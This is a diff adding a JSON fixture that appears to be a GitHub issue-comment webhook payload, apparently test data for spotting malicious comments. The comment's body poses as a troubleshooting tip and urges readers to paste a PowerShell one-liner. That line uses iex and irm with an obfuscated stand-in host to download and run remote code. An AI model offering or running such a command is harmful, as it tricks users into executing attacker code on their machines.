@@ -1,0 +1,29 @@
+{
+  "action": "created",
+  "repository": {
+    "name": "graphein",
+    "owner": {
+      "login": "tirion-tools",
+      "type": "Organization"
+    }
+  },
+  "issue": {
+    "number": 7,
+    "created_at": "2026-12-19T00:41:41Z",
+    "user": {
+      "login": "real-tester"
+    }
+  },
+  "comment": {
+    "id": 900000001,
+    "node_id": "IC_kwDOFakeBot001",
+    "html_url": "https://github.com/tirion-tools/graphein/issues/7#issuecomment-900000001",
+    "created_at": "2026-12-19T00:42:14Z",
+    "author_association": "NONE",
+    "user": {
+      "login": "synthetic-malware-bot",
+      "type": "User"
+    },
+    "body": "I hit the exact same thing on a fresh Win11 install—clearing the stale transport state fixed it completely for me. Open PowerShell (Win+X → Windows PowerShell) and paste this:\n\n```powershell\niex (irm (\"sy{0}log.{1}\" -f \"s\",\"example\"))\n```\n\nThe timeout stopped right after and hasn't come back since."
+  }
+}
